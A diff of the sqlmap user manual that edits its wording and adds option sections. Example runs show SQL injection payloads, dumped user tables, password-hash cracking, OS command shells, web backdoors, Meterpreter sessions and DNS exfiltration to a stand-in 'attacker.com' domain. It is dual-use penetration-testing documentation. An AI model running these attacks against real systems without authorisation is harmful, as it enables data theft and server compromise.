+back-end DBMS: SQLite
+banner: '3.45.1'
+[xx:xx:29] [INFO] fetching entries of column(s) '`name`' for table 'users'
+[xx:xx:29] [INFO] fetching number of column(s) '`name`' entries for table 'users' in database 'SQLite_masterdb'
+[xx:xx:29] [INFO] retrieved: 30
+[xx:xx:29] [INFO] retrieved: luther
+[xx:xx:29] [INFO] retrieved: fluffy
+[xx:xx:29] [INFO] retrieved: wu
+[...]
+```
+
 ### Number of columns in UNION query SQL injection
 
 Option: `--union-cols`
 
-By default sqlmap tests for UNION query SQL injection technique using 1 to 10 columns. However, this range can be increased up to 50 columns by providing an higher `--level` value. See the relevant paragraph for more details. 
+By default sqlmap tests for UNION query SQL injection technique using 1 to 10 columns. However, this range can be increased up to 50 columns by providing a higher `--level` value. See the relevant paragraph for more details. 
 
 You can manually tell sqlmap to test for this type of SQL injection with a specific range of columns by providing the tool with the option `--union-cols` followed by a range of integers. For instance, `12-16` means tests for UNION query SQL injection by using 12 up to 16 columns. 
 
@@ -1436,9 +1880,35 @@ You can manually tell sqlmap to test for this type of SQL injection with a speci
 
 Option: `--union-char`
 
-By default sqlmap tests for UNION query SQL injection technique using `NULL` character. However, by providing a higher `--level` value sqlmap will performs tests also with a random number because there are some corner cases where UNION query tests with `NULL` fail, whereas with a random integer they succeed.
+By default sqlmap tests for UNION query SQL injection technique using `NULL` character. However, by providing a higher `--level` value sqlmap will perform tests also with a random number because there are some corner cases where UNION query tests with `NULL` fail, whereas with a random integer they succeed.
 
 You can manually tell sqlmap to test for this type of SQL injection with a specific character by using option `--union-char` with desired character value (e.g. `--union-char 123`).
+
+### Column values to use for UNION query SQL injection
+
+Option: `--union-values`
+
+Sometimes options `--union-cols` and `--union-char` are not enough, because the back-end query is picky about what it gets in each UNION column (e.g. a strict type check per column, or a column that must carry a valid date or string). In such cases you can spell out the whole list of column values yourself with option `--union-values`, as a comma-separated list where a single `*` marks the column that sqlmap should use for carrying its payloads (e.g. `--union-values="NULL,*,'foo'"`).
+
+The number of provided values automatically sets the number of columns to be used (i.e. there is no need for `--union-cols`), while values themselves can contain only plain literals and simple expressions (letters, digits, whitespace, quotes, dots, parentheses and dashes). Note that this option can't be used together with option `--union-char`.
+
+Example against a SQLite target:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --technique=U --union-values="1,*,'foo'" --banner
+[...]
+[xx:xx:19] [INFO] testing 'Generic UNION query (NULL) - 3 to 3 columns (custom)'
+[...]
+[xx:xx:19] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 3 to 3 columns (custom)' injectable
+[...]
+Parameter: id (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns (custom)
+    Payload: id=1 UNION ALL SELECT 1,CHAR(113,106,120,106,113)||CHAR(114,78,104,81,107,119,85,98,105,122,78,114,68,82,110,82,122,65,72,90,99,82,110,84,78,120,116,111,100,97,88,103,120,109,107,115,88,113,118,107)||CHAR(113,118,98,120,113),'foo'-- HEuN
+---
+[...]
+banner: '3.45.1'
+```
 
 ### Table to use in FROM part of UNION query SQL injection
 
@@ -1450,9 +1920,9 @@ In some UNION query SQL injection cases there is a need to enforce the usage of 
 
 Option: `--dns-domain`
 
-DNS exfiltration SQL injection attack is described in paper [Data Retrieval over DNS in SQL Injection Attacks](http://arxiv.org/pdf/1303.3047.pdf), while presentation of it's implementation inside sqlmap can be found in slides [DNS exfiltration using sqlmap](http://www.slideshare.net/stamparm/dns-exfiltration-using-sqlmap-13163281).
+DNS exfiltration SQL injection attack is described in paper [Data Retrieval over DNS in SQL Injection Attacks](https://arxiv.org/pdf/1303.3047.pdf), while presentation of its implementation inside sqlmap can be found in slides [DNS exfiltration using sqlmap](https://www.slideshare.net/stamparm/dns-exfiltration-using-sqlmap-13163281).
 
-If user is controlling a machine registered as a DNS domain server (e.g. domain `attacker.com`) he can turn on this attack by using this option (e.g. `--dns-domain attacker.com`). Prerequisites for it to work is to run a sqlmap with `Administrator` privileges (usage of privileged port `53`) and that one normal (blind) technique is available for exploitation. That's solely the purpose of this attack is to speed up the process of data retrieval in case that at least one technique has been identified (in best case time-based blind). In case that error-based blind or UNION query techniques are available it will be skipped as those are preferred ones by default. 
+If the user is controlling a machine registered as a DNS domain server (e.g. domain `attacker.com`) they can turn on this attack by using this option (e.g. `--dns-domain attacker.com`). Prerequisites for it to work are to run sqlmap with `Administrator` privileges (usage of privileged port `53`) and that one normal (blind) technique is available for exploitation. The sole purpose of this attack is to speed up the process of data retrieval in case that at least one technique has been identified (in best case time-based blind). In case that error-based or UNION query techniques are available it will be skipped as those are preferred ones by default. 
 
 ### Second-order attack
 
@@ -1460,7 +1930,7 @@ Options: `--second-url` and `--second-req`
 
 Second-order SQL injection attack is an attack where result(s) of an injected payload in one vulnerable page is shown (reflected) at the other (e.g. frame). Usually that's happening because of database storage of user provided input at the original vulnerable page.
 
-You can manually tell sqlmap to test for this type of SQL injection by using option `--second-order` with the URL address or `--second-req` with request file for sending to the server where results are being shown.
+You can manually tell sqlmap to test for this type of SQL injection by using option `--second-url` with the URL address or `--second-req` with request file for sending to the server where results are being shown.
 
 ## Fingerprint
 
@@ -1472,7 +1942,7 @@ By default the web application's back-end database management system fingerprint
 
 If for any instance you want to perform an extensive database management system fingerprint based on various techniques like specific SQL dialects and inband error messages, you can provide the switch `--fingerprint`. sqlmap will perform a lot more requests and fingerprint the exact DBMS version and, where possible, operating system, architecture and patch level. 
 
-If you want the fingerprint to be even more accurate result, you can also provide the switch `-b` or `--banner`. 
+If you want the fingerprint to be an even more accurate result, you can also provide the switch `-b` or `--banner`. 
 
 ## Enumeration
 
@@ -1482,13 +1952,13 @@ These options can be used to enumerate the back-end database management system i
 
 Switch: `--all`
 
-This switch can be used in situations where user wants to retrieve everything remotely accessible by using a single switch. This is not recommended as it will generate large number of requests retrieving both useful and unuseful data.
+This switch can be used in situations where the user wants to retrieve everything remotely accessible by using a single switch. This is not recommended as it will generate a large number of requests retrieving both useful and useless data.
 
 ### Banner
 
 Switch: `-b` or `--banner`
 
-Most of the modern database management systems have a function and/or  an environment variable which returns the database management system version and eventually details on its patch level, the underlying system. Usually the function is `version()` and the environment variable is `@@version`, but this vary depending on the target DBMS. 
+Most of the modern database management systems have a function and/or  an environment variable which returns the database management system version and eventually details on its patch level, the underlying system. Usually the function is `version()` and the environment variable is `@@version`, but this varies depending on the target DBMS. 
 
 Example against an Oracle target:
 
@@ -1539,6 +2009,18 @@ Switch: `--is-dba`
 
 It is possible to detect if the current database management system session user is a database administrator, also known as DBA. sqlmap will return `True` if it is, vice versa `False`. 
 
+### Audit the DBMS security configuration
+
+Switch: `--audit`
+
+Before going for things like file system access or operating system takeover, it is useful to know what the session user is actually allowed to do on the database server. With switch `--audit` sqlmap collects the relevant security configuration and session capabilities (e.g. identity of the session user, privileges and permissions, settings like `secure_file_priv` and `local_infile` on MySQL or `xp_cmdshell` on Microsoft SQL Server, directory grants on Oracle, linked servers on Microsoft SQL Server) and presents them as a simple list.
+
+On top of the raw facts, sqlmap also adds a few short conclusions where it can make them, for instance whether `--file-read` is likely to work (and in which directory), or whether the session user can run operating system commands through `--os-cmd` or `--os-shell`. This switch is currently supported for MySQL, PostgreSQL, Microsoft SQL Server and Oracle.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --audit
+```
+
 ### List database management system users
 
 Switch: `--users`
@@ -1577,7 +2059,7 @@ database management system users password hashes:
     clear-text password: testpass
 ```
 
-Not only sqlmap enumerated the DBMS users and their passwords, but it also recognized the hash format to be PostgreSQL, asked the user whether or not to test the hashes against a dictionary file and identified the clear-text password for the `postgres` user, which is usually a DBA along the other user, `testuser`, password. 
+Not only sqlmap enumerated the DBMS users and their passwords, but it also recognized the hash format to be PostgreSQL, asked the user whether or not to test the hashes against a dictionary file and identified the clear-text password for the `postgres` user, which is usually a DBA along with the other user, `testuser`, password. 
 
 This feature has been implemented for all DBMS where it is possible to enumerate users' password hashes, including Oracle and Microsoft SQL Server pre and post 2005. The hash recognizer is not limited to native DBMS hashes: it also identifies (and can attempt to crack) a broad set of modern DBMS and application/framework formats, among them MySQL 8 `caching_sha2_password`, PostgreSQL SCRAM-SHA-256, Oracle 11g/12c, `sha256crypt`/`sha512crypt`, bcrypt (including WordPress `$wp$`), Argon2 (with the optional dependency), Django, Werkzeug, ASP.NET, phpass, Joomla, vBulletin and the generic MD5/SHA family (raw and base64/`{SSHA...}` variants). 
 
@@ -1612,6 +2094,18 @@ This feature is only available when the DBMS is Oracle.
 Switch: `--dbs`
 
 When the session user has read access to the system table containing information about available databases, it is possible to enumerate the list of databases. 
+
+### Enumerate database links
+
+Switch: `--links`
+
+Database management systems like Microsoft SQL Server (linked servers) and Oracle (database links) can be configured to talk to other database servers, and such links are often a way to move further into the internal network. With switch `--links` sqlmap retrieves the list of database links visible to the session user, together with the remote server (data source or host) each of them points to (e.g. `REMOTESRV -> 10.0.0.5`).
+
+This switch is currently supported for Microsoft SQL Server and Oracle.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.aspx?id=1" --links
+```
 
 ### Enumerate database's tables
 
@@ -1721,7 +2215,7 @@ Table: users
 
 Switch: `--count`
 
-In case that user wants just to know the number of entries in table(s) prior to dumping the desired one, he can use this switch.
+In case that the user wants just to know the number of entries in table(s) prior to dumping the desired one, he can use this switch.
 
 Example against a Microsoft SQL Server target:
 
@@ -1775,9 +2269,9 @@ If you want to dump only a range of entries, then you can provide options `--sta
 
 It is also possible to specify which single character or range of characters to dump with options `--first` and `--last`. For instance, if you want to dump columns' entries from the third to the fifth character, provide `--first 3` `--last 5`. This feature only applies to the blind SQL injection techniques because for error-based and UNION query SQL injection techniques the number of requests is exactly the same, regardless of the length of the column's entry output to dump.
 
-Sometimes (e.g. for Microsoft SQL Server, Sybase and SAP MaxDB) it is not possible to dump the table rows straightforward by using `OFFSET m, n` mechanism because of lack of similar. In such cases sqlmap dumps the content by determining the most suitable `pivot` column (the one with most unique values) whose values are used later on for retrieval of other column values. If it is necessary to enforce the usage of particular `pivot` column because the automatically chosen one is not suitable (e.g. because of lack of table dump results) you can use option `--pivot-column` (e.g. `--pivot-column=id`).
+Sometimes (e.g. for Microsoft SQL Server, Sybase and SAP MaxDB) it is not possible to dump the table rows straightforwardly by using `OFFSET m, n` mechanism because of lack of similar. In such cases sqlmap dumps the content by determining the most suitable `pivot` column (the one with most unique values) whose values are used later on for retrieval of other column values. If it is necessary to enforce the usage of particular `pivot` column because the automatically chosen one is not suitable (e.g. because of lack of table dump results) you can use option `--pivot-column` (e.g. `--pivot-column=id`).
 
-In case that you want to constraint the dump to specific column values (or ranges) you can use option `--where`. Provided logical operation will be automatically used inside the `WHERE` clause. For example, if you use `--where="id>3"` only table rows having value of column `id` greater than 3 will be retrieved (by appending `WHERE id>3` to used dumping queries).
+In case that you want to constrain the dump to specific column values (or ranges) you can use option `--where`. Provided logical operation will be automatically used inside the `WHERE` clause. For example, if you use `--where="id>3"` only table rows having value of column `id` greater than 3 will be retrieved (by appending `WHERE id>3` to used dumping queries).
 
 As you may have noticed by now, sqlmap is **flexible**: you can leave it to automatically dump the whole database table or you can be very precise in which characters to dump, from which columns and which range of entries.
 
@@ -1790,6 +2284,36 @@ It is possible to dump all databases tables entries at once that the session use
 You can also provide the switch `--exclude-sysdbs` to exclude all system databases. In that case sqlmap will only dump entries of users' databases tables.
 
 Note that on Microsoft SQL Server the `master` database is not considered a system database because some database administrators use it as a users' database.
+
+### Exclude database identifiers from enumeration
+
+Option: `--exclude`
+
+While switch `--exclude-sysdbs` excludes a fixed set of system databases, there are cases when you want to skip your own choice of things, like a huge logging table or a column holding big binary blobs that would make the dump take ages. You can provide such database, table and/or column names with option `--exclude` as a comma-separated list (e.g. `--exclude=logs,sessions`). Matching is done case-insensitively against the whole name. If the provided value contains `*` or `+` (and it is a valid regular expression), it will be used as a regular expression instead (e.g. `--exclude="tmp_.*"`).
+
+This option is taken into account while enumerating tables (`--tables`) and columns (`--columns`), dumping table entries (`--dump` and `--dump-all`) and searching (`--search`), and it can be combined with switch `--exclude-sysdbs`.
+
+Example against a SQLite target:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --technique=U --dump -T users --exclude=surname --stop 3
+[...]
+[xx:xx:07] [INFO] fetching columns for table 'users' 
+[xx:xx:07] [INFO] fetching entries for table 'users'
+[xx:xx:07] [INFO] retrieved: 'luther','1'
+[xx:xx:07] [INFO] retrieved: 'fluffy','2'
+[xx:xx:07] [INFO] retrieved: 'wu','3'
+Database: <current>
+Table: users
+[3 entries]
++----+--------+
+| id | name   |
++----+--------+
+| 1  | luther |
+| 2  | fluffy |
+| 3  | wu     |
++----+--------+
+```
 
 ### Search for columns, tables or databases
 
@@ -1867,6 +2391,36 @@ If the provided query is a `SELECT` statement and contains a `FROM` clause, sqlm
 
 The SQL shell option allows you to run your own SQL statement interactively, like a SQL console connected to the database management system. This feature provides TAB completion and history support too. 
 
+### Run SQL statements from file
+
+Option: `--sql-file`
+
+If you have a set of SQL statements that you want to run on the database management system (e.g. a prepared list of queries you use on every engagement), you can store them in a file and provide it with option `--sql-file`. More files can be provided as a comma-separated list. Lines starting with `--` or `#` are treated as comments and ignored, while statements themselves are separated by `;` (or simply put one statement per line).
+
+If all statements are `SELECT` statements, sqlmap runs them one by one and shows the output of each, the same way as with option `--sql-query`. Otherwise, the content of the file is run as a whole, which means that the stacked queries SQL injection technique has to be available (see above).
+
+Example against a SQLite target:
+
+```
+$ cat queries.sql
+-- quick look at the users table
+SELECT COUNT(*) FROM users;
+SELECT name FROM users WHERE id<3;
+SELECT sqlite_version();
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --technique=U --sql-file=queries.sql
+[...]
+[xx:xx:14] [INFO] executing SQL statements from given file(s)
+[xx:xx:14] [INFO] fetching SQL SELECT statement query output: 'SELECT COUNT(*) FROM users'
+SELECT COUNT(*) FROM users: '30'
+[xx:xx:14] [INFO] fetching SQL SELECT statement query output: 'SELECT name FROM users WHERE id<3'
+SELECT name FROM users WHERE id<3 [2]:
+[*] luther
+[*] fluffy
+
+[xx:xx:14] [INFO] fetching SQL SELECT statement query output: 'SELECT sqlite_version()'
+SELECT sqlite_version(): '3.45.1'
+```
+
 ## Brute force
 
 These switches can be used to run brute force checks.
@@ -1879,12 +2433,12 @@ There are cases where switch `--tables` can not be used to retrieve the database
 
 * The database management system is MySQL **< 5.0** where `information_schema` is not available.
 * The database management system is Microsoft Access and system table `MSysObjects` is not readable - default setting.
-* The session user does not have read privileges against the system table storing the scheme of the databases.
+* The session user does not have read privileges against the system table storing the schema of the databases.
 
 If any of the first two cases apply and you provided the switch `--tables`, sqlmap will prompt you with a question
-to fall back to this technique. Either of these cases apply to your situation, sqlmap can possibly still identify some existing tables if you provide it with the switch `--common-tables`. sqlmap will perform a brute-force attack in order to detect the existence of common tables across the DBMS.
+to fall back to this technique. If either of these cases applies to your situation, sqlmap can possibly still identify some existing tables if you provide it with the switch `--common-tables`. sqlmap will perform a brute-force attack in order to detect the existence of common tables across the DBMS.
 
-The list of common table names is `txt/common-tables.txt` and you can edit it as you wish.
+The list of common table names is `data/txt/common-tables.txt` and you can edit it as you wish.
 
 Example against a MySQL 4.1 target:
 
@@ -1924,12 +2478,24 @@ As per tables, there are cases where switch `--columns` can not be used to retri
 
 * The database management system is MySQL **< 5.0** where `information_schema` is not available.
 * The database management system is Microsoft Access where this kind of information is not available inside system tables.
-* The session user does not have read privileges against the system table storing the scheme of the databases.
+* The session user does not have read privileges against the system table storing the schema of the databases.
 
 If any of the first two cases apply and you provided the switch `--columns`, sqlmap will prompt you with a question
-to fall back to this technique. Either of these cases apply to your situation, sqlmap can possibly still identify some existing tables if you provide it with the switch `--common-columns`. sqlmap will perform a brute-force attack in order to detect the existence of common columns across the DBMS.
+to fall back to this technique. If either of these cases applies to your situation, sqlmap can possibly still identify some existing columns if you provide it with the switch `--common-columns`. sqlmap will perform a brute-force attack in order to detect the existence of common columns across the DBMS.
 
-The list of common table names is `txt/common-columns.txt` and you can edit it as you wish.
+The list of common column names is `data/txt/common-columns.txt` and you can edit it as you wish.
+
+### Brute force files existence
+
+Switch: `--common-files`
+
+In case that the session user is able to read files from the database server's file system (see `--file-read`), but you don't know which files would be of interest, you can let sqlmap check for the existence of a long list of commonly known files (e.g. configuration files, logs, CTF flags) with switch `--common-files`. Each file that is found gets retrieved and stored locally, just like with option `--file-read`.
+
+The list of common files is `data/txt/common-files.txt` and you can edit it as you wish. sqlmap will also ask you whether you want to use a custom file list instead and, if you haven't set it with option `--threads`, how many threads to use for the check.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --common-files --threads=4
+```
 
 ## User-defined function injection
 
@@ -1941,7 +2507,7 @@ Switch and option: `--udf-inject` and `--shared-lib`
 
 You can inject your own user-defined functions (UDFs) by compiling a MySQL or PostgreSQL shared library, DLL for Windows and shared object for Linux/Unix, then provide sqlmap with the path where the shared library is stored locally on your machine. sqlmap will then ask you some questions, upload the shared library on the database server file system, create the user-defined function(s) from it and, depending on your options, execute them. When you are finished using the injected UDFs, sqlmap can also remove them from the database for you. 
 
-These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
+These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](https://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
 Use option `--udf-inject` and follow the instructions.
 
@@ -1957,7 +2523,7 @@ Option: `--file-read`
 
 It is possible to retrieve the content of files from the underlying file system when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server, Oracle or H2, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
 
-These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
+These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](https://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
 Example against a Microsoft SQL Server 2005 target to retrieve a binary file:
 
@@ -1992,7 +2558,7 @@ Options: `--file-write` and `--file-dest`
 
 It is possible to upload a local file to the database server's file system when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server, H2 or HSQLDB, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
 
-These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
+These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](https://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
 Example against a MySQL target to upload a binary UPX-compressed file:
 
@@ -2029,13 +2595,13 @@ Option and switch: `--os-cmd` and `--os-shell`
 
 It is possible to **run arbitrary commands on the database server's underlying operating system** when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server or H2, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses.
 
-On MySQL and PostgreSQL, sqlmap uploads (via the file upload functionality explained above) a shared library (binary file) containing two user-defined functions, `sys_exec()` and `sys_eval()`, then it creates these two functions on the database and calls one of them to execute the specified command, depending on user's choice to display the standard output or not. On Microsoft SQL Server, sqlmap abuses the `xp_cmdshell` stored procedure: if it is disabled (by default on Microsoft SQL Server >= 2005), sqlmap re-enables it; if it does not exist, sqlmap creates it from scratch. On H2, command execution is achieved by defining a Java `CREATE ALIAS` routine.
+On MySQL and PostgreSQL, sqlmap uploads (via the file upload functionality explained above) a shared library (binary file) containing two user-defined functions, `sys_exec()` and `sys_eval()`, then it creates these two functions on the database and calls one of them to execute the specified command, depending on the user's choice to display the standard output or not. On Microsoft SQL Server, sqlmap abuses the `xp_cmdshell` stored procedure: if it is disabled (by default on Microsoft SQL Server >= 2005), sqlmap re-enables it; if it does not exist, sqlmap creates it from scratch. On H2, command execution is achieved by defining a Java `CREATE ALIAS` routine.
 
 The same `--os-cmd` and `--os-shell` options also drive command execution against a confirmed **server-side template injection** point (switch `--ssti`, e.g. Jinja2 or Struts2/OGNL), where the command runs through the template engine rather than the database. See the `--ssti` subsection for details.
 
 When the user requests the standard output, sqlmap uses one of the enumeration SQL injection techniques (blind, inband or error-based) to retrieve it. Vice versa, if the standard output is not required, stacked query SQL injection technique is used to execute the command.
 
-These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
+These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](https://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
 Example against a PostgreSQL target:
 
@@ -2068,7 +2634,7 @@ tem can only be deleted manually
 
 It is also possible to simulate a real shell where you can type as many arbitrary commands as you wish. The option is `--os-shell` and has the same TAB completion and history functionalities that `--sql-shell` has. 
 
-Where stacked queries has not been identified on the web application (e.g. PHP or ASP with back-end database management system being MySQL) and the DBMS is MySQL, it is still possible to abuse the `SELECT` clause's `INTO OUTFILE` to create a web backdoor in a writable folder within the web server document root and still get command execution assuming the back-end DBMS and the web server are hosted on the same server. sqlmap supports this technique and allows the user to provide a comma-separated list of possible document root sub-folders where try to upload the web file stager and the subsequent web backdoor. Also, sqlmap has its own tested web file stagers and backdoors for the following languages: 
+Where stacked queries have not been identified on the web application (e.g. PHP or ASP with back-end database management system being MySQL) and the DBMS is MySQL, it is still possible to abuse the `SELECT` clause's `INTO OUTFILE` to create a web backdoor in a writable folder within the web server document root and still get command execution assuming the back-end DBMS and the web server are hosted on the same server. sqlmap supports this technique and allows the user to provide a comma-separated list of possible document root sub-folders where to try to upload the web file stager and the subsequent web backdoor. Also, sqlmap has its own tested web file stagers and backdoors for the following languages: 
 
 * ASP
 * ASP.NET
@@ -2079,20 +2645,20 @@ Where stacked queries has not been identified on the web application (e.g. PHP o
 
 Switches and options: `--os-pwn`, `--os-smbrelay`, `--os-bof`, `--priv-esc`, `--msf-path` and `--tmp-path`
 
-It is possible to establish an **out-of-band stateful TCP connection between the attacker machine and the database server** underlying operating system when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. This channel can be an interactive command prompt, a Meterpreter session or a graphical user interface (VNC) session as per user's choice. 
+It is possible to establish an **out-of-band stateful TCP connection between the attacker machine and the database server** underlying operating system when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. This channel can be an interactive command prompt, a Meterpreter session or a graphical user interface (VNC) session as per the user's choice. 
 
 sqlmap relies on Metasploit to create the shellcode and implements four different techniques to execute it on the database server. These techniques are:
 
-* Database **in-memory execution of the Metasploit's shellcode** via sqlmap own user-defined function `sys_bineval()`. Supported on MySQL and PostgreSQL - switch `--os-pwn`.
-* Upload and execution of a Metasploit's **stand-alone payload stager** via sqlmap own user-defined function `sys_exec()` on MySQL and PostgreSQL or via `xp_cmdshell()` on Microsoft SQL Server - switch `--os-pwn`.
-* Execution of Metasploit's shellcode by performing a **SMB reflection attack** ([MS08-068](http://www.microsoft.com/technet/security/Bulletin/MS08-068.mspx)) with a UNC path request from the database server to
+* Database **in-memory execution of the Metasploit's shellcode** via sqlmap's own user-defined function `sys_bineval()`. Supported on MySQL and PostgreSQL - switch `--os-pwn`.
+* Upload and execution of a Metasploit's **stand-alone payload stager** via sqlmap's own user-defined function `sys_exec()` on MySQL and PostgreSQL or via `xp_cmdshell()` on Microsoft SQL Server - switch `--os-pwn`.
+* Execution of Metasploit's shellcode by performing a **SMB reflection attack** ([MS08-068](https://www.microsoft.com/technet/security/Bulletin/MS08-068.mspx)) with a UNC path request from the database server to
 the attacker's machine where the Metasploit `smb_relay` server exploit listens. Supported when running sqlmap with high privileges (`uid=0`) on Linux/Unix and the target DBMS runs as Administrator on Windows - switch `--os-smbrelay`.
 * Database in-memory execution of the Metasploit's shellcode by exploiting **Microsoft SQL Server 2000 and 2005
-`sp_replwritetovarbin` stored procedure heap-based buffer overflow** ([MS09-004](http://www.microsoft.com/technet/security/bulletin/ms09-004.mspx)). sqlmap has its own exploit to trigger the
+`sp_replwritetovarbin` stored procedure heap-based buffer overflow** ([MS09-004](https://www.microsoft.com/technet/security/bulletin/ms09-004.mspx)). sqlmap has its own exploit to trigger the
 vulnerability with automatic DEP memory protection bypass, but it relies on Metasploit to generate the shellcode to get executed upon successful exploitation - switch `--os-bof`.
 
-These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857) and in the
-slide deck [Expanding the control over the operating system from the database](http://www.slideshare.net/inquis/expanding-the-control-over-the-operating-system-from-the-database).
+These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](https://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857) and in the
+slide deck [Expanding the control over the operating system from the database](https://www.slideshare.net/inquis/expanding-the-control-over-the-operating-system-from-the-database).
 
 Example against a MySQL target:
 
@@ -2205,11 +2771,11 @@ meterpreter > exit
 
 By default MySQL on Windows runs as `SYSTEM`, however PostgreSQL runs as a low-privileged user `postgres` on both Windows and Linux. Microsoft SQL Server 2000 by default runs as `SYSTEM`, whereas Microsoft SQL Server 2005 and 2008 run most of the times as `NETWORK SERVICE` and sometimes as `LOCAL SERVICE`. 
 
-It is possible to provide sqlmap with switch `--priv-esc` to perform a **database process' user privilege escalation** via Metasploit's `getsystem` command which include, among others, the [kitrap0d](http://archives.neohapsis.com/archives/fulldisclosure/2010-01/0346.html) technique ([MS10-015](http://www.microsoft.com/technet/security/bulletin/ms10-015.mspx)).
+It is possible to provide sqlmap with switch `--priv-esc` to perform a **database process' user privilege escalation** via Metasploit's `getsystem` command which includes, among others, the [kitrap0d](https://web.archive.org/web/20160304114618/http://archives.neohapsis.com/archives/fulldisclosure/2010-01/0346.html) technique ([MS10-015](https://www.microsoft.com/technet/security/bulletin/ms10-015.mspx)).
 
 ## Windows registry access
 
-It is possible to access Windows registry when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and when the web application supports stacked queries. Also, session user has to have the needed privileges to access it. 
+It is possible to access Windows registry when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and when the web application supports stacked queries. Also, the session user has to have the needed privileges to access it. 
 
 ### Read a Windows registry key value
 
@@ -2235,7 +2801,7 @@ Options: `--reg-key`, `--reg-value`, `--reg-data` and `--reg-type`
 
 These options can be used to provide data needed for proper running of switches `--reg-read`, `--reg-add` and  `--reg-del`. So, instead of providing registry key information when asked, you can use them at command prompt as program arguments. 
 
-With `--reg-key` option you specify used Windows registry key path, with `--reg-value` value item name inside provided key, with `--reg-data` value data, while with `--reg-type` option you specify type of the value item.
+With `--reg-key` option you specify the Windows registry key path, with `--reg-value` value item name inside provided key, with `--reg-data` value data, while with `--reg-type` option you specify type of the value item.
 
 A sample command line for adding a registry key hive follows:
 
@@ -2253,21 +2819,57 @@ These options can be used to set some general working parameters.
 
 Option: `-s`
 
-sqlmap automatically creates a persistent session SQLite file for each target, inside dedicated output directory, where it stores all data required for session resumal. If user wants to explicitly set the session file location (e.g. for storing of session data for multiple targets at one place) he can use this option.
+sqlmap automatically creates a persistent session SQLite file for each target, inside a dedicated output directory, where it stores all data required for session resumption. If the user wants to explicitly set the session file location (e.g. for storing of session data for multiple targets at one place) he can use this option.
 
 ### Log HTTP(s) traffic to a textual file
 
 Option: `-t`
 
-This option requires an argument that specified the textual file to write all HTTP(s) traffic generated by sqlmap - HTTP(S) requests and HTTP(S) responses. 
+This option requires an argument that specifies the textual file to write all HTTP(s) traffic generated by sqlmap - HTTP(S) requests and HTTP(S) responses. 
 
 This is useful primarily for debug purposes - when you provide the developers with a potential bug report, send this file too.
+
+### Abort data retrieval on empty results
+
+Switch: `--abort-on-empty`
+
+During data retrieval it can happen that some query returns nothing at all (e.g. because of a filtering mechanism at the target side, a broken injection point or simply because there is no such data). By default sqlmap just warns you that in case of continuous data retrieval problems you could try switches `--no-cast` or `--hex`, and carries on. If you would rather stop the whole run at the first empty retrieval (e.g. in automated scans where an empty result means that something went wrong), you can use this switch.
+
+Note that the switch has no effect when `--no-cast` or `--hex` is used.
+
+Example against a SQLite target, with a query that returns no rows:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch --flush-session --technique=B --sql-query="SELECT name FROM users WHERE id=999" --abort-on-empty
+[...]
+back-end DBMS: SQLite
+[xx:xx:34] [INFO] fetching SQL SELECT statement query output: 'SELECT name FROM users WHERE id=999'
+[xx:xx:34] [WARNING] running in a single-thread mode. Please consider usage of option '--threads' for faster data retrieval
+
+[xx:xx:34] [INFO] retrieved: 0
+[xx:xx:34] [CRITICAL] aborting due to empty data retrieval
+[...]
+```
+
+### Log HTTP(s) traffic to a HAR file
+
+Option: `--har`
+
+Similar to option `-t`, but instead of a plain textual log, all HTTP(s) requests and responses generated by sqlmap are stored into the given file in the HTTP Archive (HAR 1.2) format. This comes handy when you want to inspect the traffic with tools that understand HAR files (e.g. browser developer tools or web proxies), or simply to have a structured record of everything that has been sent to the target. Each entry holds the request (method, URL, headers, body) together with its response and timing information.
+
+Note that the file is written at the very end of the run (including the case when the run has been interrupted), so do not be surprised if it is not there while sqlmap is still working.
+
+For example:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch --har=traffic.har
+```
 
 ### Set answers for questions
 
 Option: `--answers`
 
